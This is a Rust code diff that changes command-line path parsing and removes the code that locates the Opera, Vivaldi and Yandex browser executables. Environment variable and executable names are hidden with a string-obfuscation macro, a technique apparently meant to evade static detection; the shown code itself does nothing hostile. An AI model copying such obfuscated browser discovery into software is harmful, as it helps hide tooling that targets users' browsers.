@@ -80,21 +80,14 @@ pub fn parse_command_line(cmdline: &str) -> (String, Vec<String>) {
                 let mut found_idx = 0;
                 
                 if !cmdline.starts_with('"') && !std::path::Path::new(&path_candidate).exists() {
-                    let mut best_file_idx = None;
-                    let mut best_dir_idx = None;
                     let mut current_build = raw_args[0].clone();
                     for i in 1..raw_args.len() {
                         current_build = format!("{} {}", current_build, raw_args[i]);
-                        let path = std::path::Path::new(&current_build);
-                        if path.is_file() {
-                            best_file_idx = Some((current_build.clone(), i));
-                        } else if path.exists() {
-                            best_dir_idx = Some((current_build.clone(), i));
+                        if std::path::Path::new(&current_build).exists() {
+                            path_candidate = current_build.clone();
+                            found_idx = i;
+                            break;
                         }
-                    }
-                    if let Some((path, idx)) = best_file_idx.or(best_dir_idx) {
-                        path_candidate = path;
-                        found_idx = idx;
                     }
                 }
                 
@@ -224,38 +217,6 @@ pub fn resolve_browser_path(program: &str) -> String {
             vec![
                 format!(r"{}\Mozilla Firefox\firefox.exe", program_files),
                 format!(r"{}\Mozilla Firefox\firefox.exe", program_files_x86),
-            ]
-        )
-    } else if prog_lower.contains("opera") {
-        let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).unwrap_or_default();
-        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
-        let program_files_x86 = std::env::var(obf_macro::obf!("ProgramFiles(x86)").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files (x86)").as_str().to_string());
-        (
-            obf_macro::obf!("opera.exe").as_str().to_string(),
-            vec![
-                format!(r"{}\Programs\Opera\opera.exe", local_appdata),
-                format!(r"{}\Opera\opera.exe", program_files),
-                format!(r"{}\Opera\opera.exe", program_files_x86),
-            ]
-        )
-    } else if prog_lower.contains("vivaldi") {
-        let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).unwrap_or_default();
-        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
-        (
-            obf_macro::obf!("vivaldi.exe").as_str().to_string(),
-            vec![
-                format!(r"{}\Vivaldi\Application\vivaldi.exe", local_appdata),
-                format!(r"{}\Vivaldi\Application\vivaldi.exe", program_files),
-            ]
-        )
-    } else if prog_lower.contains("yandex") {
-        let local_appdata = std::env::var(obf_macro::obf!("LOCALAPPDATA").as_str()).unwrap_or_default();
-        let program_files = std::env::var(obf_macro::obf!("ProgramFiles").as_str()).unwrap_or_else(|_| obf_macro::obf!("C:\\Program Files").as_str().to_string());
-        (
-            obf_macro::obf!("browser.exe").as_str().to_string(),
-            vec![
-                format!(r"{}\Yandex\YandexBrowser\Application\browser.exe", local_appdata),
-                format!(r"{}\Yandex\YandexBrowser\Application\browser.exe", program_files),
             ]
         )
     } else {
